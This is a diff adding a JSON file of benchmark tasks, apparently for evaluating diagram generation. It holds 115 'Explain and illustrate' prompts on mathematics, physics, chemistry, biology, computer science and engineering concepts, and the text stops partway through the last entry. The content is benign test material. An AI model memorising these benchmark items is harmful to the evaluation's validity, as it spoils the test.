@@ -1,0 +1,1905 @@
+{
+  "version": 1,
+  "tasks": [
+    {
+      "id": "bench_001",
+      "domain": "Mathematics",
+      "title": "Vector field curl visualization",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Vector field curl visualization"
+    },
+    {
+      "id": "bench_002",
+      "domain": "Mathematics",
+      "title": "Bayes theorem area diagram",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Bayes theorem area diagram"
+    },
+    {
+      "id": "bench_003",
+      "domain": "Mathematics",
+      "title": "Eigenvalue shear transformation",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Eigenvalue shear transformation"
+    },
+    {
+      "id": "bench_004",
+      "domain": "Mathematics",
+      "title": "Taylor series polynomial approximation",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Taylor series polynomial approximation"
+    },
+    {
+      "id": "bench_005",
+      "domain": "Mathematics",
+      "title": "Normal vs t-distribution tails",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Normal vs t-distribution tails"
+    },
+    {
+      "id": "bench_006",
+      "domain": "Mathematics",
+      "title": "Unit circle trig projections",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Unit circle trig projections"
+    },
+    {
+      "id": "bench_007",
+      "domain": "Mathematics",
+      "title": "Riemann sum trapezoidal integration",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Riemann sum trapezoidal integration"
+    },
+    {
+      "id": "bench_008",
+      "domain": "Mathematics",
+      "title": "Matrix multiplication dot-product grid",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Matrix multiplication dot-product grid"
+    },
+    {
+      "id": "bench_009",
+      "domain": "Mathematics",
+      "title": "Conic sections plane intersections",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Conic sections plane intersections"
+    },
+    {
+      "id": "bench_010",
+      "domain": "Mathematics",
+      "title": "Complex plane Euler rotation",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Complex plane Euler rotation"
+    },
+    {
+      "id": "bench_011",
+      "domain": "Mathematics",
+      "title": "Bipartite graph Hall marriage theorem",
+      "category": "follow_up_edit",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Bipartite graph Hall marriage theorem"
+    },
+    {
+      "id": "bench_012",
+      "domain": "Mathematics",
+      "title": "Markov chain stationary transition",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Markov chain stationary transition"
+    },
+    {
+      "id": "bench_013",
+      "domain": "Mathematics",
+      "title": "Gradient descent contour saddle point",
+      "category": "source_grounded",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Gradient descent contour saddle point"
+    },
+    {
+      "id": "bench_014",
+      "domain": "Mathematics",
+      "title": "Set theory De Morgan Venn diagram",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Set theory De Morgan Venn diagram"
+    },
+    {
+      "id": "bench_015",
+      "domain": "Mathematics",
+      "title": "Fourier square wave harmonics",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Fourier square wave harmonics"
+    },
+    {
+      "id": "bench_016",
+      "domain": "Mathematics",
+      "title": "Convex vs non-convex epigraph",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Convex vs non-convex epigraph"
+    },
+    {
+      "id": "bench_017",
+      "domain": "Mathematics",
+      "title": "Shortest path Dijkstra relaxation",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Shortest path Dijkstra relaxation"
+    },
+    {
+      "id": "bench_018",
+      "domain": "Mathematics",
+      "title": "Logarithmic vs exponential inverse",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Logarithmic vs exponential inverse"
+    },
+    {
+      "id": "bench_019",
+      "domain": "Mathematics",
+      "title": "Polar rose curve r=cos(3theta)",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Polar rose curve r=cos(3theta)"
+    },
+    {
+      "id": "bench_020",
+      "domain": "Mathematics",
+      "title": "Probability tree conditional branches",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Probability tree conditional branches"
+    },
+    {
+      "id": "bench_021",
+      "domain": "Physics",
+      "title": "Convex lens ray tracing focal point",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Convex lens ray tracing focal point"
+    },
+    {
+      "id": "bench_022",
+      "domain": "Physics",
+      "title": "Mach-Zehnder optical interferometer",
+      "category": "follow_up_edit",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Mach-Zehnder optical interferometer"
+    },
+    {
+      "id": "bench_023",
+      "domain": "Physics",
+      "title": "Inclined plane normal and friction forces",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Inclined plane normal and friction forces"
+    },
+    {
+      "id": "bench_024",
+      "domain": "Physics",
+      "title": "Double-slit interference fringe pattern",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Double-slit interference fringe pattern"
+    },
+    {
+      "id": "bench_025",
+      "domain": "Physics",
+      "title": "Carnot cycle P-V thermodynamic loop",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Carnot cycle P-V thermodynamic loop"
+    },
+    {
+      "id": "bench_026",
+      "domain": "Physics",
+      "title": "Simple harmonic pendulum phase space",
+      "category": "source_grounded",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Simple harmonic pendulum phase space"
+    },
+    {
+      "id": "bench_027",
+      "domain": "Physics",
+      "title": "Magnetic field around current-carrying solenoid",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Magnetic field around current-carrying solenoid"
+    },
+    {
+      "id": "bench_028",
+      "domain": "Physics",
+      "title": "Projectile motion parabolic velocity components",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Projectile motion parabolic velocity components"
+    },
+    {
+      "id": "bench_029",
+      "domain": "Physics",
+      "title": "Standing wave harmonics in open pipe",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Standing wave harmonics in open pipe"
+    },
+    {
+      "id": "bench_030",
+      "domain": "Physics",
+      "title": "Photoelectric effect stopping potential",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Photoelectric effect stopping potential"
+    },
+    {
+      "id": "bench_031",
+      "domain": "Physics",
+      "title": "Snell law refraction across air-glass boundary",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Snell law refraction across air-glass boundary"
+    },
+    {
+      "id": "bench_032",
+      "domain": "Physics",
+      "title": "RLC series resonance impedance phasor",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: RLC series resonance impedance phasor"
+    },
+    {
+      "id": "bench_033",
+      "domain": "Physics",
+      "title": "Kepler second law equal areas swept",
+      "category": "follow_up_edit",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Kepler second law equal areas swept"
+    },
+    {
+      "id": "bench_034",
+      "domain": "Physics",
+      "title": "Doppler shift moving wave fronts",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Doppler shift moving wave fronts"
+    },
+    {
+      "id": "bench_035",
+      "domain": "Physics",
+      "title": "Wheatstone bridge balanced resistors",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Wheatstone bridge balanced resistors"
+    },
+    {
+      "id": "bench_036",
+      "domain": "Physics",
+      "title": "Nuclear fission chain reaction",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Nuclear fission chain reaction"
+    },
+    {
+      "id": "bench_037",
+      "domain": "Physics",
+      "title": "Bernoulli venturi pressure drop",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Bernoulli venturi pressure drop"
+    },
+    {
+      "id": "bench_038",
+      "domain": "Physics",
+      "title": "Electric dipole field lines",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Electric dipole field lines"
+    },
+    {
+      "id": "bench_039",
+      "domain": "Physics",
+      "title": "Compton scattering photon-electron collision",
+      "category": "source_grounded",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Compton scattering photon-electron collision"
+    },
+    {
+      "id": "bench_040",
+      "domain": "Physics",
+      "title": "Blackbody radiation Planck curves",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Blackbody radiation Planck curves"
+    },
+    {
+      "id": "bench_041",
+      "domain": "Chemistry",
+      "title": "SN2 backside nucleophilic attack",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: SN2 backside nucleophilic attack"
+    },
+    {
+      "id": "bench_042",
+      "domain": "Chemistry",
+      "title": "Atomic orbital 2p vs sp3 hybridization",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Atomic orbital 2p vs sp3 hybridization"
+    },
+    {
+      "id": "bench_043",
+      "domain": "Chemistry",
+      "title": "Caffeine verified molecular structure",
+      "category": "novel_concept",
+      "strategy": "specialized_renderer",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Caffeine verified molecular structure"
+    },
+    {
+      "id": "bench_044",
+      "domain": "Chemistry",
+      "title": "Born-Haber ionic lattice energy cycle",
+      "category": "follow_up_edit",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Born-Haber ionic lattice energy cycle"
+    },
+    {
+      "id": "bench_045",
+      "domain": "Chemistry",
+      "title": "Acid-base titration equivalence curve",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Acid-base titration equivalence curve"
+    },
+    {
+      "id": "bench_046",
+      "domain": "Chemistry",
+      "title": "Cis-trans alkene stereoisomerism",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Cis-trans alkene stereoisomerism"
+    },
+    {
+      "id": "bench_047",
+      "domain": "Chemistry",
+      "title": "Galvanic Daniell cell salt bridge",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Galvanic Daniell cell salt bridge"
+    },
+    {
+      "id": "bench_048",
+      "domain": "Chemistry",
+      "title": "Maxwell-Boltzmann activation energy shift",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Maxwell-Boltzmann activation energy shift"
+    },
+    {
+      "id": "bench_049",
+      "domain": "Chemistry",
+      "title": "Benzene delocalized pi cloud",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Benzene delocalized pi cloud"
+    },
+    {
+      "id": "bench_050",
+      "domain": "Chemistry",
+      "title": "Le Chatelier equilibrium shift",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Le Chatelier equilibrium shift"
+    },
+    {
+      "id": "bench_051",
+      "domain": "Chemistry",
+      "title": "Hydrogen bonding in water lattice",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Hydrogen bonding in water lattice"
+    },
+    {
+      "id": "bench_052",
+      "domain": "Chemistry",
+      "title": "VSEPR tetrahedral vs trigonal planar",
+      "category": "source_grounded",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: VSEPR tetrahedral vs trigonal planar"
+    },
+    {
+      "id": "bench_053",
+      "domain": "Chemistry",
+      "title": "Catalyzed vs uncatalyzed reaction coordinate",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Catalyzed vs uncatalyzed reaction coordinate"
+    },
+    {
+      "id": "bench_054",
+      "domain": "Chemistry",
+      "title": "Chromatography Rf separation column",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Chromatography Rf separation column"
+    },
+    {
+      "id": "bench_055",
+      "domain": "Chemistry",
+      "title": "Aspirin verified structure with annotations",
+      "category": "follow_up_edit",
+      "strategy": "specialized_renderer",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Aspirin verified structure with annotations"
+    },
+    {
+      "id": "bench_056",
+      "domain": "Chemistry",
+      "title": "Phase diagram triple and critical points",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Phase diagram triple and critical points"
+    },
+    {
+      "id": "bench_057",
+      "domain": "Chemistry",
+      "title": "Polymer addition chain propagation",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Polymer addition chain propagation"
+    },
+    {
+      "id": "bench_058",
+      "domain": "Chemistry",
+      "title": "Covalent vs ionic electron density",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Covalent vs ionic electron density"
+    },
+    {
+      "id": "bench_059",
+      "domain": "Chemistry",
+      "title": "Buffers Henderson-Hasselbalch plateau",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Buffers Henderson-Hasselbalch plateau"
+    },
+    {
+      "id": "bench_060",
+      "domain": "Chemistry",
+      "title": "Mass spectrometry fragmentation spectrum",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Mass spectrometry fragmentation spectrum"
+    },
+    {
+      "id": "bench_061",
+      "domain": "Biology",
+      "title": "Annotated chloroplast thylakoid and stroma",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Annotated chloroplast thylakoid and stroma"
+    },
+    {
+      "id": "bench_062",
+      "domain": "Biology",
+      "title": "Mitochondrial electron transport chain",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Mitochondrial electron transport chain"
+    },
+    {
+      "id": "bench_063",
+      "domain": "Biology",
+      "title": "DNA replication fork leading and lagging",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: DNA replication fork leading and lagging"
+    },
+    {
+      "id": "bench_064",
+      "domain": "Biology",
+      "title": "CRISPR-Cas9 guide RNA cleavage",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: CRISPR-Cas9 guide RNA cleavage"
+    },
+    {
+      "id": "bench_065",
+      "domain": "Biology",
+      "title": "Action potential sodium-potassium depolarization",
+      "category": "source_grounded",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Action potential sodium-potassium depolarization"
+    },
+    {
+      "id": "bench_066",
+      "domain": "Biology",
+      "title": "Synaptic vesicle neurotransmitter release",
+      "category": "follow_up_edit",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Synaptic vesicle neurotransmitter release"
+    },
+    {
+      "id": "bench_067",
+      "domain": "Biology",
+      "title": "Lac operon transcription regulation",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Lac operon transcription regulation"
+    },
+    {
+      "id": "bench_068",
+      "domain": "Biology",
+      "title": "Mitosis metaphase-anaphase spindle",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Mitosis metaphase-anaphase spindle"
+    },
+    {
+      "id": "bench_069",
+      "domain": "Biology",
+      "title": "Nephron glomerular filtration loop",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Nephron glomerular filtration loop"
+    },
+    {
+      "id": "bench_070",
+      "domain": "Biology",
+      "title": "Alveolar gas exchange capillary gradient",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Alveolar gas exchange capillary gradient"
+    },
+    {
+      "id": "bench_071",
+      "domain": "Biology",
+      "title": "Calvin cycle carbon fixation",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Calvin cycle carbon fixation"
+    },
+    {
+      "id": "bench_072",
+      "domain": "Biology",
+      "title": "Antibody-antigen Fab binding",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Antibody-antigen Fab binding"
+    },
+    {
+      "id": "bench_073",
+      "domain": "Biology",
+      "title": "Ribosome translation tRNA A-P-E sites",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Ribosome translation tRNA A-P-E sites"
+    },
+    {
+      "id": "bench_074",
+      "domain": "Biology",
+      "title": "Plant xylem-phloem vascular bundle",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Plant xylem-phloem vascular bundle"
+    },
+    {
+      "id": "bench_075",
+      "domain": "Biology",
+      "title": "Mendelian dihybrid Punnett ratios",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Mendelian dihybrid Punnett ratios"
+    },
+    {
+      "id": "bench_076",
+      "domain": "Biology",
+      "title": "Cardiac cycle Wiggers pressure curves",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Cardiac cycle Wiggers pressure curves"
+    },
+    {
+      "id": "bench_077",
+      "domain": "Biology",
+      "title": "Enzyme competitive vs allosteric inhibition",
+      "category": "follow_up_edit",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Enzyme competitive vs allosteric inhibition"
+    },
+    {
+      "id": "bench_078",
+      "domain": "Biology",
+      "title": "Ecological trophic energy pyramid",
+      "category": "source_grounded",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Ecological trophic energy pyramid"
+    },
+    {
+      "id": "bench_079",
+      "domain": "Biology",
+      "title": "SARS-CoV-2 spike ACE2 entry",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: SARS-CoV-2 spike ACE2 entry"
+    },
+    {
+      "id": "bench_080",
+      "domain": "Biology",
+      "title": "Photosystem II Z-scheme",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Photosystem II Z-scheme"
+    },
+    {
+      "id": "bench_081",
+      "domain": "Computer Science",
+      "title": "Transformer multi-head self-attention",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Transformer multi-head self-attention"
+    },
+    {
+      "id": "bench_082",
+      "domain": "Computer Science",
+      "title": "CPU L1-L2-L3 cache hierarchy and TLB",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: CPU L1-L2-L3 cache hierarchy and TLB"
+    },
+    {
+      "id": "bench_083",
+      "domain": "Computer Science",
+      "title": "TCP three-way handshake state machine",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: TCP three-way handshake state machine"
+    },
+    {
+      "id": "bench_084",
+      "domain": "Computer Science",
+      "title": "Raft consensus leader election",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Raft consensus leader election"
+    },
+    {
+      "id": "bench_085",
+      "domain": "Computer Science",
+      "title": "B+ tree node split on insertion",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: B+ tree node split on insertion"
+    },
+    {
+      "id": "bench_086",
+      "domain": "Computer Science",
+      "title": "Virtual memory page table walk",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Virtual memory page table walk"
+    },
+    {
+      "id": "bench_087",
+      "domain": "Computer Science",
+      "title": "Quicksort Lomuto partition steps",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Quicksort Lomuto partition steps"
+    },
+    {
+      "id": "bench_088",
+      "domain": "Computer Science",
+      "title": "LSM-tree memtable SSTable compaction",
+      "category": "follow_up_edit",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: LSM-tree memtable SSTable compaction"
+    },
+    {
+      "id": "bench_089",
+      "domain": "Computer Science",
+      "title": "TLS 1.3 handshake key exchange",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: TLS 1.3 handshake key exchange"
+    },
+    {
+      "id": "bench_090",
+      "domain": "Computer Science",
+      "title": "Garbage collection tri-color marking",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Garbage collection tri-color marking"
+    },
+    {
+      "id": "bench_091",
+      "domain": "Computer Science",
+      "title": "MapReduce shuffle and reduce phases",
+      "category": "source_grounded",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: MapReduce shuffle and reduce phases"
+    },
+    {
+      "id": "bench_092",
+      "domain": "Computer Science",
+      "title": "Consistent hashing ring virtual nodes",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Consistent hashing ring virtual nodes"
+    },
+    {
+      "id": "bench_093",
+      "domain": "Computer Science",
+      "title": "Backpropagation computation graph chain rule",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Backpropagation computation graph chain rule"
+    },
+    {
+      "id": "bench_094",
+      "domain": "Computer Science",
+      "title": "SIMD vector lane parallel add",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: SIMD vector lane parallel add"
+    },
+    {
+      "id": "bench_095",
+      "domain": "Computer Science",
+      "title": "Bloom filter bit array hashing",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Bloom filter bit array hashing"
+    },
+    {
+      "id": "bench_096",
+      "domain": "Computer Science",
+      "title": "RISC-V 5-stage pipeline hazard",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: RISC-V 5-stage pipeline hazard"
+    },
+    {
+      "id": "bench_097",
+      "domain": "Computer Science",
+      "title": "Paxos prepare-promise-accept phases",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Paxos prepare-promise-accept phases"
+    },
+    {
+      "id": "bench_098",
+      "domain": "Computer Science",
+      "title": "AVL tree left-right rotation",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: AVL tree left-right rotation"
+    },
+    {
+      "id": "bench_099",
+      "domain": "Computer Science",
+      "title": "Docker union filesystem overlay layers",
+      "category": "follow_up_edit",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Docker union filesystem overlay layers"
+    },
+    {
+      "id": "bench_100",
+      "domain": "Computer Science",
+      "title": "Neural network residual skip connection",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Neural network residual skip connection"
+    },
+    {
+      "id": "bench_101",
+      "domain": "Engineering",
+      "title": "Op-amp inverting amplifier feedback",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Op-amp inverting amplifier feedback"
+    },
+    {
+      "id": "bench_102",
+      "domain": "Engineering",
+      "title": "PID controller closed-loop block diagram",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: PID controller closed-loop block diagram"
+    },
+    {
+      "id": "bench_103",
+      "domain": "Engineering",
+      "title": "Four-bar linkage kinematic coupler",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Four-bar linkage kinematic coupler"
+    },
+    {
+      "id": "bench_104",
+      "domain": "Engineering",
+      "title": "Cantilever beam shear and bending moment",
+      "category": "source_grounded",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Cantilever beam shear and bending moment"
+    },
+    {
+      "id": "bench_105",
+      "domain": "Engineering",
+      "title": "CMOS NAND gate transistor schematic",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: CMOS NAND gate transistor schematic"
+    },
+    {
+      "id": "bench_106",
+      "domain": "Engineering",
+      "title": "Heat exchanger counter-flow profile",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Heat exchanger counter-flow profile"
+    },
+    {
+      "id": "bench_107",
+      "domain": "Engineering",
+      "title": "Buck DC-DC converter switching inductor",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Buck DC-DC converter switching inductor"
+    },
+    {
+      "id": "bench_108",
+      "domain": "Engineering",
+      "title": "Truss Warren bridge tension-compression",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Truss Warren bridge tension-compression"
+    },
+    {
+      "id": "bench_109",
+      "domain": "Engineering",
+      "title": "Airfoil lift and boundary layer",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Airfoil lift and boundary layer"
+    },
+    {
+      "id": "bench_110",
+      "domain": "Engineering",
+      "title": "Turbine Brayton cycle schematic",
+      "category": "follow_up_edit",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Turbine Brayton cycle schematic"
+    },
+    {
+      "id": "bench_111",
+      "domain": "Engineering",
+      "title": "Half-wave rectifier diode ripple",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Half-wave rectifier diode ripple"
+    },
+    {
+      "id": "bench_112",
+      "domain": "Engineering",
+      "title": "Planetary gear train sun-planet-ring",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Planetary gear train sun-planet-ring"
+    },
+    {
+      "id": "bench_113",
+      "domain": "Engineering",
+      "title": "Stress-strain curve yield and necking",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Stress-strain curve yield and necking"
+    },
+    {
+      "id": "bench_114",
+      "domain": "Engineering",
+      "title": "Phase-locked loop frequency synthesizer",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Phase-locked loop frequency synthesizer"
+    },
+    {
+      "id": "bench_115",
+      "domain": "Engineering",
+      "title": "Two-stroke engine cross-section",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
